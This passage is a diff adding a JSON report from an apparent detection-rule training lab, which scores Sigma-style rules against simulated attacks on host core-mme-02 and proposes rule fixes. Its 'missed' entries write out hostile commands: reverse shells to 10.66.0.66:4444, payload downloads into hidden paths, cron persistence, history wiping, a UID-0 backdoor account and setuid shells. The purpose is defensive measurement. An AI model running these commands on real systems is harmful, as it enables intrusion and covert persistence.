@@ -1,0 +1,2110 @@
+{
+  "generated": "2026-12-06 20:09",
+  "progress": {
+    "days": [
+      {
+        "day": 1,
+        "labs": 2,
+        "train_events": 6,
+        "train_first_pct": 50.0,
+        "train_now_pct": 50.0,
+        "test_events": 3,
+        "test_first_pct": 66.7,
+        "test_now_pct": 66.7
+      },
+      {
+        "day": 2,
+        "labs": 2,
+        "train_events": 3,
+        "train_first_pct": 66.7,
+        "train_now_pct": 66.7,
+        "test_events": 3,
+        "test_first_pct": 100.0,
+        "test_now_pct": 100.0
+      },
+      {
+        "day": 3,
+        "labs": 2,
+        "train_events": 3,
+        "train_first_pct": 66.7,
+        "train_now_pct": 100.0,
+        "test_events": 3,
+        "test_first_pct": 33.3,
+        "test_now_pct": 66.7
+      },
+      {
+        "day": 4,
+        "labs": 2,
+        "train_events": 2,
+        "train_first_pct": 50.0,
+        "train_now_pct": 50.0,
+        "test_events": 2,
+        "test_first_pct": 50.0,
+        "test_now_pct": 50.0
+      },
+      {
+        "day": 5,
+        "labs": 2,
+        "train_events": 2,
+        "train_first_pct": 50.0,
+        "train_now_pct": 100.0,
+        "test_events": 2,
+        "test_first_pct": 50.0,
+        "test_now_pct": 100.0
+      },
+      {
+        "day": 6,
+        "labs": 2,
+        "train_events": 2,
+        "train_first_pct": 0.0,
+        "train_now_pct": 100.0,
+        "test_events": 2,
+        "test_first_pct": 0.0,
+        "test_now_pct": 100.0
+      },
+      {
+        "day": 7,
+        "labs": 2,
+        "train_events": 2,
+        "train_first_pct": 0.0,
+        "train_now_pct": 0.0,
+        "test_events": 2,
+        "test_first_pct": 0.0,
+        "test_now_pct": 0.0
+      },
+      {
+        "day": 8,
+        "labs": 4,
+        "train_events": 5,
+        "train_first_pct": 20.0,
+        "train_now_pct": 20.0,
+        "test_events": 6,
+        "test_first_pct": 16.7,
+        "test_now_pct": 16.7
+      },
+      {
+        "day": 9,
+        "labs": 1,
+        "train_events": 0,
+        "train_first_pct": null,
+        "train_now_pct": null,
+        "test_events": 6,
+        "test_first_pct": 83.3,
+        "test_now_pct": 83.3
+      }
+    ],
+    "overall": {
+      "train": {
+        "events": 25,
+        "detected": 14,
+        "pct": 56.0
+      },
+      "test": {
+        "events": 29,
+        "detected": 18,
+        "pct": 62.1
+      }
+    }
+  },
+  "labs": [
+    [
+      1,
+      "D1 T1059.004 Unix shell: reverse shell (test)",
+      "test",
+      66.7,
+      66.7,
+      1
+    ],
+    [
+      1,
+      "D1 T1059.004 Unix shell: reverse shell (train)",
+      "train",
+      50.0,
+      50.0,
+      1
+    ],
+    [
+      2,
+      "D2 T1140 Decode payload and execute (test)",
+      "test",
+      100.0,
+      100.0,
+      1
+    ],
+    [
+      2,
+      "D2 T1140 Decode payload and execute (train)",
+      "train",
+      66.7,
+      66.7,
+      1
+    ],
+    [
+      3,
+      "D3 T1105 Ingress tool transfer (test)",
+      "test",
+      33.3,
+      66.7,
+      1
+    ],
+    [
+      3,
+      "D3 T1105 Ingress tool transfer (train)",
+      "train",
+      66.7,
+      100.0,
+      1
+    ],
+    [
+      4,
+      "D4 T1053.003 Scheduled task: cron (test)",
+      "test",
+      50.0,
+      50.0,
+      1
+    ],
+    [
+      4,
+      "D4 T1053.003 Scheduled task: cron (train)",
+      "train",
+      50.0,
+      50.0,
+      1
+    ],
+    [
+      5,
+      "D5 T1070.003 Clear command history (test)",
+      "test",
+      50.0,
+      100.0,
+      1
+    ],
+    [
+      5,
+      "D5 T1070.003 Clear command history (train)",
+      "train",
+      50.0,
+      100.0,
+      1
+    ],
+    [
+      6,
+      "D6 T1136.001 Create local account (test)",
+      "test",
+      0.0,
+      100.0,
+      1
+    ],
+    [
+      6,
+      "D6 T1136.001 Create local account (train)",
+      "train",
+      0.0,
+      100.0,
+      1
+    ],
+    [
+      7,
+      "D7 T1548.001 Setuid / setgid (test)",
+      "test",
+      0.0,
+      0.0,
+      1
+    ],
+    [
+      7,
+      "D7 T1548.001 Setuid / setgid (train)",
+      "train",
+      0.0,
+      0.0,
+      1
+    ],
+    [
+      8,
+      "D8 T1082 System information discovery (test)",
+      "test",
+      50.0,
+      50.0,
+      1
+    ],
+    [
+      8,
+      "D8 T1110.003 Password spraying over SSH (test)",
+      "test",
+      0.0,
+      0.0,
+      1
+    ],
+    [
+      8,
+      "D8 T1082 System information discovery (train)",
+      "train",
+      50.0,
+      50.0,
+      1
+    ],
+    [
+      8,
+      "D8 T1110.003 Password spraying over SSH (train)",
+      "train",
+      0.0,
+      0.0,
+      1
+    ],
+    [
+      9,
+      "D9 Intrusion chain on core-mme-02",
+      "test",
+      83.3,
+      83.3,
+      1
+    ]
+  ],
+  "rules": [
+    [
+      "Bash Interactive Shell",
+      "weak",
+      49.0,
+      1
+    ],
+    [
+      "Certutil Download",
+      "weak",
+      64.8,
+      1
+    ],
+    [
+      "Curl Usage on Linux",
+      "weak",
+      87.8,
+      2
+    ],
+    [
+      "Decode Base64 Encoded Text",
+      "weak",
+      49.0,
+      1
+    ],
+    [
+      "Domain Account Discovery",
+      "weak",
+      58.5,
+      1
+    ],
+    [
+      "Download File To Potentially Suspicious Directory Via Wget",
+      "weak",
+      49.0,
+      2
+    ],
+    [
+      "Encoded PowerShell Command",
+      "weak",
+      71.5,
+      1
+    ],
+    [
+      "Event Log Cleared with Wevtutil",
+      "weak",
+      79.8,
+      1
+    ],
+    [
+      "History File Deletion",
+      "weak",
+      49.0,
+      1
+    ],
+    [
+      "Inline Python Execution - Spawn Shell Via OS System Library",
+      "weak",
+      49.0,
+      1
+    ],
+    [
+      "LSASS Dump with ProcDump",
+      "weak",
+      72.2,
+      1
+    ],
+    [
+      "Linux Base64 Encoded Pipe to Shell",
+      "weak",
+      49.0,
+      1
+    ],
+    [
+      "Linux Local Account Created",
+      "acceptable",
+      100.0,
+      1
+    ],
+    [
+      "Linux Reverse Shell",
+      "strong",
+      91.7,
+      2
+    ],
+    [
+      "Linux Shell History Tampering",
+      "weak",
+      93.8,
+      1
+    ],
+    [
+      "Linux Shell Pipe to Shell",
+      "weak",
+      49.0,
+      1
+    ],
+    [
+      "Local Account Created",
+      "weak",
+      61.6,
+      1
+    ],
+    [
+      "Microsoft Defender Real-Time Protection Disabled",
+      "weak",
+      83.3,
+      1
+    ],
+    [
+      "Named Pipe Created Via Mkfifo",
+      "weak",
+      49.0,
+      1
+    ],
+    [
+      "Potential Netcat Reverse Shell Execution",
+      "weak",
+      49.0,
+      1
+    ],
+    [
+      "Potential Perl Reverse Shell Execution",
+      "weak",
+      49.0,
+      1
+    ],
+    [
+      "Potentially Suspicious Named Pipe Created Via Mkfifo",
+      "weak",
+      49.0,
+      1
+    ],
+    [
+      "Python One-Liners with Base64 Decoding - Linux",
+      "weak",
+      49.0,
+      1
+    ],
+    [
+      "Python Reverse Shell Execution Via PTY And Socket Modules",
+      "weak",
+      49.0,
+      1
+    ],
+    [
+      "Run Key Persistence to User Profile",
+      "weak",
+      50.2,
+      1
+    ],
+    [
+      "Rundll32 Script Execution",
+      "weak",
+      72.2,
+      1
+    ],
+    [
+      "Scheduled Cron Task/Job - Linux",
+      "weak",
+      49.0,
+      1
+    ],
+    [
+      "Scheduled Task Created",
+      "weak",
+      66.9,
+      1
+    ],
+    [
+      "Setuid and Setgid",
+      "weak",
+      49.0,
+      1
+    ],
+    [
+      "Suspicious Download and Execute Pattern via Curl/Wget",
+      "unverified",
+      49.0,
+      1
+    ],
+    [
+      "System Information Discovery",
+      "weak",
+      78.5,
+      2
+    ]
+  ],
+  "days": [
+    {
+      "day": 1,
+      "labs": [
+        {
+          "technique": "T1059.004",
+          "split": "train",
+          "id": 1,
+          "lab": "D1 T1059.004 Unix shell: reverse shell (train)",
+          "day": 1,
+          "techniques": [
+            "T1059.004"
+          ],
+          "malicious": 6,
+          "detected": 3,
+          "detection_pct": 50.0,
+          "benign": 22,
+          "false_positives": 2,
+          "fp_by_rule": {
+            "System Information Discovery": 1,
+            "Curl Usage on Linux": 1
+          },
+          "caught_by": [
+            "Bash Interactive Shell",
+            "Linux Reverse Shell",
+            "Named Pipe Created Via Mkfifo",
+            "Potential Perl Reverse Shell Execution",
+            "Potentially Suspicious Named Pipe Created Via Mkfifo"
+          ],
+          "missed": [
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/bin/sh",
+              "CommandLine": "/bin/sh -i",
+              "ParentImage": "/usr/bin/bash"
+            },
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/usr/bin/nc",
+              "CommandLine": "nc 10.66.0.66 4444",
+              "ParentImage": "/usr/bin/bash"
+            },
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/bin/sh",
+              "CommandLine": "/bin/sh -i",
+              "ParentImage": "/usr/bin/perl"
+            }
+          ],
+          "solved_at": 1796576874.2746112,
+          "first": {
+            "detection_pct": 50.0,
+            "false_positives": 2,
+            "at": 1796576874.2746112
+          }
+        },
+        {
+          "technique": "T1059.004",
+          "split": "test",
+          "id": 2,
+          "lab": "D1 T1059.004 Unix shell: reverse shell (test)",
+          "day": 1,
+          "techniques": [
+            "T1059.004"
+          ],
+          "malicious": 3,
+          "detected": 2,
+          "detection_pct": 66.7,
+          "benign": 22,
+          "false_positives": 2,
+          "fp_by_rule": {
+            "System Information Discovery": 1,
+            "Curl Usage on Linux": 1
+          },
+          "caught_by": [
+            "Linux Reverse Shell",
+            "Python Reverse Shell Execution Via PTY And Socket Modules"
+          ],
+          "missed": [
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/usr/bin/socat",
+              "CommandLine": "socat exec:bash -li,pty,stderr,setsid,sigint,sane tcp:10.66.0.66:4444",
+              "ParentImage": "/usr/bin/bash"
+            }
+          ],
+          "solved_at": 1796576874.3073282,
+          "first": {
+            "detection_pct": 66.7,
+            "false_positives": 2,
+            "at": 1796576874.3073282
+          }
+        }
+      ],
+      "alerts": 9,
+      "fixes_proposed": [
+        {
+          "rule": "Inline Python Execution - Spawn Shell Via OS System Library",
+          "proposed": false,
+          "changes": [],
+          "before": 49.0,
+          "after": 49.0
+        },
+        {
+          "rule": "Linux Reverse Shell",
+          "proposed": true,
+          "changes": [
+            "Added '/dev/udp/' to CommandLine|contains in selection 'selection'.",
+            "Added ' -e /bin/' to CommandLine|contains in selection 'selection'.",
+            "Added 'socket.socket' to CommandLine|contains in selection 'selection'.",
+            "Added '/tmp/f' to CommandLine|contains in selection 'selection'.",
+            "Added 'getprotobyname' to CommandLine|contains in selection 'selection'.",
+            "Set status: test.",
+            "Wrote a description.",
+            "Set author.",
+            "Documented falsepositives."
+          ],
+          "before": 63.0,
+          "after": 91.7
+        },
+        {
+          "rule": "Potential Netcat Reverse Shell Execution",
+          "proposed": false,
+          "changes": [],
+          "before": 49.0,
+          "after": 49.0
+        },
+        {
+          "rule": "Suspicious Download and Execute Pattern via Curl/Wget",
+          "proposed": false,
+          "changes": [],
+          "before": 49.0,
+          "after": 49.0
+        }
+      ],
+      "approved": 1,
+      "blind": [],
+      "progress": {
+        "solved": 2,
+        "days": [
+          {
+            "day": 1,
+            "labs": 2,
+            "train_events": 6,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 3,
+            "test_first_pct": 66.7,
+            "test_now_pct": 66.7
+          }
+        ],
+        "overall": {
+          "train": {
+            "events": 6,
+            "detected": 3,
+            "pct": 50.0
+          },
+          "test": {
+            "events": 3,
+            "detected": 2,
+            "pct": 66.7
+          }
+        }
+      }
+    },
+    {
+      "day": 2,
+      "labs": [
+        {
+          "technique": "T1140",
+          "split": "train",
+          "id": 3,
+          "lab": "D2 T1140 Decode payload and execute (train)",
+          "day": 2,
+          "techniques": [
+            "T1140"
+          ],
+          "malicious": 3,
+          "detected": 2,
+          "detection_pct": 66.7,
+          "benign": 22,
+          "false_positives": 2,
+          "fp_by_rule": {
+            "System Information Discovery": 1,
+            "Curl Usage on Linux": 1
+          },
+          "caught_by": [
+            "Decode Base64 Encoded Text",
+            "Python One-Liners with Base64 Decoding - Linux"
+          ],
+          "missed": [
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/usr/bin/openssl",
+              "CommandLine": "openssl base64 -d",
+              "ParentImage": "/usr/bin/bash"
+            }
+          ],
+          "solved_at": 1796576879.6800947,
+          "first": {
+            "detection_pct": 66.7,
+            "false_positives": 2,
+            "at": 1796576879.6800947
+          }
+        },
+        {
+          "technique": "T1140",
+          "split": "test",
+          "id": 4,
+          "lab": "D2 T1140 Decode payload and execute (test)",
+          "day": 2,
+          "techniques": [
+            "T1140"
+          ],
+          "malicious": 3,
+          "detected": 3,
+          "detection_pct": 100.0,
+          "benign": 22,
+          "false_positives": 2,
+          "fp_by_rule": {
+            "System Information Discovery": 1,
+            "Curl Usage on Linux": 1
+          },
+          "caught_by": [
+            "Decode Base64 Encoded Text"
+          ],
+          "missed": [],
+          "solved_at": 1796576879.7117991,
+          "first": {
+            "detection_pct": 100.0,
+            "false_positives": 2,
+            "at": 1796576879.7117991
+          }
+        }
+      ],
+      "alerts": 6,
+      "fixes_proposed": [
+        {
+          "rule": "Linux Base64 Encoded Pipe to Shell",
+          "proposed": false,
+          "changes": [],
+          "before": 49.0,
+          "after": 49.0
+        },
+        {
+          "rule": "Linux Shell Pipe to Shell",
+          "proposed": false,
+          "changes": [],
+          "before": 49.0,
+          "after": 49.0
+        }
+      ],
+      "approved": 0,
+      "blind": [],
+      "progress": {
+        "solved": 4,
+        "days": [
+          {
+            "day": 1,
+            "labs": 2,
+            "train_events": 6,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 3,
+            "test_first_pct": 66.7,
+            "test_now_pct": 66.7
+          },
+          {
+            "day": 2,
+            "labs": 2,
+            "train_events": 3,
+            "train_first_pct": 66.7,
+            "train_now_pct": 66.7,
+            "test_events": 3,
+            "test_first_pct": 100.0,
+            "test_now_pct": 100.0
+          }
+        ],
+        "overall": {
+          "train": {
+            "events": 9,
+            "detected": 5,
+            "pct": 55.6
+          },
+          "test": {
+            "events": 6,
+            "detected": 5,
+            "pct": 83.3
+          }
+        }
+      }
+    },
+    {
+      "day": 3,
+      "labs": [
+        {
+          "technique": "T1105",
+          "split": "train",
+          "id": 5,
+          "lab": "D3 T1105 Ingress tool transfer (train)",
+          "day": 3,
+          "techniques": [
+            "T1105"
+          ],
+          "malicious": 3,
+          "detected": 2,
+          "detection_pct": 66.7,
+          "benign": 22,
+          "false_positives": 2,
+          "fp_by_rule": {
+            "System Information Discovery": 1,
+            "Curl Usage on Linux": 1
+          },
+          "caught_by": [
+            "Curl Usage on Linux"
+          ],
+          "missed": [
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/usr/bin/wget",
+              "CommandLine": "wget -q -O- http://10.66.0.66:8080/payload.sh",
+              "ParentImage": "/usr/bin/bash"
+            }
+          ],
+          "solved_at": 1796576885.2905579,
+          "first": {
+            "detection_pct": 66.7,
+            "false_positives": 2,
+            "at": 1796576885.2905579
+          }
+        },
+        {
+          "technique": "T1105",
+          "split": "test",
+          "id": 6,
+          "lab": "D3 T1105 Ingress tool transfer (test)",
+          "day": 3,
+          "techniques": [
+            "T1105"
+          ],
+          "malicious": 3,
+          "detected": 1,
+          "detection_pct": 33.3,
+          "benign": 22,
+          "false_positives": 2,
+          "fp_by_rule": {
+            "System Information Discovery": 1,
+            "Curl Usage on Linux": 1
+          },
+          "caught_by": [
+            "Curl Usage on Linux"
+          ],
+          "missed": [
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/usr/bin/wget",
+              "CommandLine": "wget -q http://10.66.0.66:8080/payload.sh -O /dev/shm/.p",
+              "ParentImage": "/usr/bin/bash"
+            },
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/usr/bin/python3",
+              "CommandLine": "python3 -c import urllib.request as u;u.urlretrieve('http://10.66.0.66:8080/payload.sh','/var/tmp/.p')",
+              "ParentImage": "/usr/bin/bash"
+            }
+          ],
+          "solved_at": 1796576885.3132834,
+          "first": {
+            "detection_pct": 33.3,
+            "false_positives": 2,
+            "at": 1796576885.3132834
+          }
+        }
+      ],
+      "alerts": 5,
+      "fixes_proposed": [
+        {
+          "rule": "Curl Usage on Linux",
+          "proposed": true,
+          "changes": [
+            "Added '/wget' to Image|endswith in selection 'selection'.",
+            "Added tactic tag attack.command_and_control."
+          ],
+          "before": 76.5,
+          "after": 87.8
+        },
+        {
+          "rule": "Download File To Potentially Suspicious Directory Via Wget",
+          "proposed": true,
+          "changes": [
+            "Added tactic tag attack.command_and_control."
+          ],
+          "before": 49.0,
+          "after": 49.0
+        }
+      ],
+      "approved": 2,
+      "blind": [],
+      "progress": {
+        "solved": 6,
+        "days": [
+          {
+            "day": 1,
+            "labs": 2,
+            "train_events": 6,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 3,
+            "test_first_pct": 66.7,
+            "test_now_pct": 66.7
+          },
+          {
+            "day": 2,
+            "labs": 2,
+            "train_events": 3,
+            "train_first_pct": 66.7,
+            "train_now_pct": 66.7,
+            "test_events": 3,
+            "test_first_pct": 100.0,
+            "test_now_pct": 100.0
+          },
+          {
+            "day": 3,
+            "labs": 2,
+            "train_events": 3,
+            "train_first_pct": 66.7,
+            "train_now_pct": 100.0,
+            "test_events": 3,
+            "test_first_pct": 33.3,
+            "test_now_pct": 66.7
+          }
+        ],
+        "overall": {
+          "train": {
+            "events": 12,
+            "detected": 8,
+            "pct": 66.7
+          },
+          "test": {
+            "events": 9,
+            "detected": 7,
+            "pct": 77.8
+          }
+        }
+      }
+    },
+    {
+      "day": 4,
+      "labs": [
+        {
+          "technique": "T1053.003",
+          "split": "train",
+          "id": 7,
+          "lab": "D4 T1053.003 Scheduled task: cron (train)",
+          "day": 4,
+          "techniques": [
+            "T1053.003"
+          ],
+          "malicious": 2,
+          "detected": 1,
+          "detection_pct": 50.0,
+          "benign": 22,
+          "false_positives": 2,
+          "fp_by_rule": {
+            "System Information Discovery": 1,
+            "Curl Usage on Linux": 1
+          },
+          "caught_by": [
+            "Scheduled Cron Task/Job - Linux"
+          ],
+          "missed": [
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/usr/bin/crontab",
+              "CommandLine": "crontab -",
+              "ParentImage": "/usr/bin/bash"
+            }
+          ],
+          "solved_at": 1796576889.5547123,
+          "first": {
+            "detection_pct": 50.0,
+            "false_positives": 2,
+            "at": 1796576889.5547123
+          }
+        },
+        {
+          "technique": "T1053.003",
+          "split": "test",
+          "id": 8,
+          "lab": "D4 T1053.003 Scheduled task: cron (test)",
+          "day": 4,
+          "techniques": [
+            "T1053.003"
+          ],
+          "malicious": 2,
+          "detected": 1,
+          "detection_pct": 50.0,
+          "benign": 22,
+          "false_positives": 2,
+          "fp_by_rule": {
+            "System Information Discovery": 1,
+            "Curl Usage on Linux": 1
+          },
+          "caught_by": [
+            "Scheduled Cron Task/Job - Linux"
+          ],
+          "missed": [
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/usr/bin/cp",
+              "CommandLine": "cp /tmp/c2 /etc/cron.d/sysupdate",
+              "ParentImage": "/usr/bin/bash"
+            }
+          ],
+          "solved_at": 1796576889.5791483,
+          "first": {
+            "detection_pct": 50.0,
+            "false_positives": 2,
+            "at": 1796576889.5791483
+          }
+        }
+      ],
+      "alerts": 4,
+      "fixes_proposed": [
+        {
+          "rule": "Scheduled Cron Task/Job - Linux",
+          "proposed": false,
+          "changes": [],
+          "before": 78.5,
+          "after": 78.5
+        }
+      ],
+      "approved": 0,
+      "blind": [],
+      "progress": {
+        "solved": 8,
+        "days": [
+          {
+            "day": 1,
+            "labs": 2,
+            "train_events": 6,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 3,
+            "test_first_pct": 66.7,
+            "test_now_pct": 66.7
+          },
+          {
+            "day": 2,
+            "labs": 2,
+            "train_events": 3,
+            "train_first_pct": 66.7,
+            "train_now_pct": 66.7,
+            "test_events": 3,
+            "test_first_pct": 100.0,
+            "test_now_pct": 100.0
+          },
+          {
+            "day": 3,
+            "labs": 2,
+            "train_events": 3,
+            "train_first_pct": 66.7,
+            "train_now_pct": 100.0,
+            "test_events": 3,
+            "test_first_pct": 33.3,
+            "test_now_pct": 66.7
+          },
+          {
+            "day": 4,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 2,
+            "test_first_pct": 50.0,
+            "test_now_pct": 50.0
+          }
+        ],
+        "overall": {
+          "train": {
+            "events": 14,
+            "detected": 9,
+            "pct": 64.3
+          },
+          "test": {
+            "events": 11,
+            "detected": 8,
+            "pct": 72.7
+          }
+        }
+      }
+    },
+    {
+      "day": 5,
+      "labs": [
+        {
+          "technique": "T1070.003",
+          "split": "train",
+          "id": 9,
+          "lab": "D5 T1070.003 Clear command history (train)",
+          "day": 5,
+          "techniques": [
+            "T1070.003"
+          ],
+          "malicious": 2,
+          "detected": 1,
+          "detection_pct": 50.0,
+          "benign": 22,
+          "false_positives": 2,
+          "fp_by_rule": {
+            "System Information Discovery": 1,
+            "Curl Usage on Linux": 1
+          },
+          "caught_by": [
+            "History File Deletion"
+          ],
+          "missed": [
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/usr/bin/ln",
+              "CommandLine": "ln -sf /dev/null /root/.bash_history",
+              "ParentImage": "/usr/bin/bash"
+            }
+          ],
+          "solved_at": 1796576893.4476337,
+          "first": {
+            "detection_pct": 50.0,
+            "false_positives": 2,
+            "at": 1796576893.4476337
+          }
+        },
+        {
+          "technique": "T1070.003",
+          "split": "test",
+          "id": 10,
+          "lab": "D5 T1070.003 Clear command history (test)",
+          "day": 5,
+          "techniques": [
+            "T1070.003"
+          ],
+          "malicious": 2,
+          "detected": 1,
+          "detection_pct": 50.0,
+          "benign": 22,
+          "false_positives": 2,
+          "fp_by_rule": {
+            "System Information Discovery": 1,
+            "Curl Usage on Linux": 1
+          },
+          "caught_by": [
+            "History File Deletion"
+          ],
+          "missed": [
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/usr/bin/truncate",
+              "CommandLine": "truncate -s 0 /root/.bash_history",
+              "ParentImage": "/usr/bin/bash"
+            }
+          ],
+          "solved_at": 1796576893.4768975,
+          "first": {
+            "detection_pct": 50.0,
+            "false_positives": 2,
+            "at": 1796576893.4768975
+          }
+        }
+      ],
+      "alerts": 4,
+      "fixes_proposed": [],
+      "approved": 0,
+      "blind": [
+        "T1070.003"
+      ],
+      "progress": {
+        "solved": 10,
+        "days": [
+          {
+            "day": 1,
+            "labs": 2,
+            "train_events": 6,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 3,
+            "test_first_pct": 66.7,
+            "test_now_pct": 66.7
+          },
+          {
+            "day": 2,
+            "labs": 2,
+            "train_events": 3,
+            "train_first_pct": 66.7,
+            "train_now_pct": 66.7,
+            "test_events": 3,
+            "test_first_pct": 100.0,
+            "test_now_pct": 100.0
+          },
+          {
+            "day": 3,
+            "labs": 2,
+            "train_events": 3,
+            "train_first_pct": 66.7,
+            "train_now_pct": 100.0,
+            "test_events": 3,
+            "test_first_pct": 33.3,
+            "test_now_pct": 66.7
+          },
+          {
+            "day": 4,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 2,
+            "test_first_pct": 50.0,
+            "test_now_pct": 50.0
+          },
+          {
+            "day": 5,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 2,
+            "test_first_pct": 50.0,
+            "test_now_pct": 50.0
+          }
+        ],
+        "overall": {
+          "train": {
+            "events": 16,
+            "detected": 10,
+            "pct": 62.5
+          },
+          "test": {
+            "events": 13,
+            "detected": 9,
+            "pct": 69.2
+          }
+        }
+      }
+    },
+    {
+      "day": 6,
+      "labs": [
+        {
+          "technique": "T1136.001",
+          "split": "train",
+          "id": 11,
+          "lab": "D6 T1136.001 Create local account (train)",
+          "day": 6,
+          "techniques": [
+            "T1136.001"
+          ],
+          "malicious": 2,
+          "detected": 0,
+          "detection_pct": 0.0,
+          "benign": 22,
+          "false_positives": 2,
+          "fp_by_rule": {
+            "System Information Discovery": 1,
+            "Curl Usage on Linux": 1
+          },
+          "caught_by": [],
+          "missed": [
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/usr/sbin/useradd",
+              "CommandLine": "useradd -M svc_upd",
+              "ParentImage": "/usr/bin/bash"
+            },
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/usr/sbin/useradd",
+              "CommandLine": "useradd -o -u 0 -M toor",
+              "ParentImage": "/usr/bin/bash"
+            }
+          ],
+          "solved_at": 1796576897.9820445,
+          "first": {
+            "detection_pct": 0.0,
+            "false_positives": 2,
+            "at": 1796576897.9820445
+          }
+        },
+        {
+          "technique": "T1136.001",
+          "split": "test",
+          "id": 12,
+          "lab": "D6 T1136.001 Create local account (test)",
+          "day": 6,
+          "techniques": [
+            "T1136.001"
+          ],
+          "malicious": 2,
+          "detected": 0,
+          "detection_pct": 0.0,
+          "benign": 22,
+          "false_positives": 2,
+          "fp_by_rule": {
+            "System Information Discovery": 1,
+            "Curl Usage on Linux": 1
+          },
+          "caught_by": [],
+          "missed": [
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/usr/sbin/adduser",
+              "CommandLine": "adduser --disabled-password --gecos  --no-create-home svc_upd2",
+              "ParentImage": "/usr/bin/bash"
+            },
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/usr/sbin/useradd",
+              "CommandLine": "/usr/sbin/useradd -M -s /bin/bash backup2",
+              "ParentImage": "/usr/bin/bash"
+            }
+          ],
+          "solved_at": 1796576898.0062225,
+          "first": {
+            "detection_pct": 0.0,
+            "false_positives": 2,
+            "at": 1796576898.0062225
+          }
+        }
+      ],
+      "alerts": 2,
+      "fixes_proposed": [],
+      "approved": 0,
+      "blind": [
+        "T1136.001"
+      ],
+      "progress": {
+        "solved": 12,
+        "days": [
+          {
+            "day": 1,
+            "labs": 2,
+            "train_events": 6,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 3,
+            "test_first_pct": 66.7,
+            "test_now_pct": 66.7
+          },
+          {
+            "day": 2,
+            "labs": 2,
+            "train_events": 3,
+            "train_first_pct": 66.7,
+            "train_now_pct": 66.7,
+            "test_events": 3,
+            "test_first_pct": 100.0,
+            "test_now_pct": 100.0
+          },
+          {
+            "day": 3,
+            "labs": 2,
+            "train_events": 3,
+            "train_first_pct": 66.7,
+            "train_now_pct": 100.0,
+            "test_events": 3,
+            "test_first_pct": 33.3,
+            "test_now_pct": 66.7
+          },
+          {
+            "day": 4,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 2,
+            "test_first_pct": 50.0,
+            "test_now_pct": 50.0
+          },
+          {
+            "day": 5,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 50.0,
+            "train_now_pct": 50.0,
+            "test_events": 2,
+            "test_first_pct": 50.0,
+            "test_now_pct": 50.0
+          },
+          {
+            "day": 6,
+            "labs": 2,
+            "train_events": 2,
+            "train_first_pct": 0.0,
+            "train_now_pct": 0.0,
+            "test_events": 2,
+            "test_first_pct": 0.0,
+            "test_now_pct": 0.0
+          }
+        ],
+        "overall": {
+          "train": {
+            "events": 18,
+            "detected": 10,
+            "pct": 55.6
+          },
+          "test": {
+            "events": 15,
+            "detected": 9,
+            "pct": 60.0
+          }
+        }
+      }
+    },
+    {
+      "day": 7,
+      "labs": [
+        {
+          "technique": "T1548.001",
+          "split": "train",
+          "id": 13,
+          "lab": "D7 T1548.001 Setuid / setgid (train)",
+          "day": 7,
+          "techniques": [
+            "T1548.001"
+          ],
+          "malicious": 2,
+          "detected": 0,
+          "detection_pct": 0.0,
+          "benign": 22,
+          "false_positives": 2,
+          "fp_by_rule": {
+            "System Information Discovery": 1,
+            "Curl Usage on Linux": 1
+          },
+          "caught_by": [],
+          "missed": [
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/usr/bin/chmod",
+              "CommandLine": "chmod u+s /tmp/.sh1",
+              "ParentImage": "/usr/bin/bash"
+            },
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/usr/bin/chmod",
+              "CommandLine": "chmod g+s /tmp/.sh3",
+              "ParentImage": "/usr/bin/bash"
+            }
+          ],
+          "solved_at": 1796576902.1918328,
+          "first": {
+            "detection_pct": 0.0,
+            "false_positives": 2,
+            "at": 1796576902.1918328
+          }
+        },
+        {
+          "technique": "T1548.001",
+          "split": "test",
+          "id": 14,
+          "lab": "D7 T1548.001 Setuid / setgid (test)",
+          "day": 7,
+          "techniques": [
+            "T1548.001"
+          ],
+          "malicious": 2,
+          "detected": 0,
+          "detection_pct": 0.0,
+          "benign": 22,
+          "false_positives": 2,
+          "fp_by_rule": {
+            "System Information Discovery": 1,
+            "Curl Usage on Linux": 1
+          },
+          "caught_by": [],
+          "missed": [
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/usr/bin/chmod",
+              "CommandLine": "chmod 4755 /tmp/.sh2",
+              "ParentImage": "/usr/bin/bash"
+            },
+            {
+              "Computer": "core-mme-02",
+              "User": "root",
+              "Image": "/usr/bin/install",
+              "CommandLine": "install -m 4755 /bin/bash /var/tmp/.sh4",
+              "ParentImage": "/usr/bin/bash"
+            }
+          ],
+          "solved_at": 1796576902.2146225,
+          "first": {
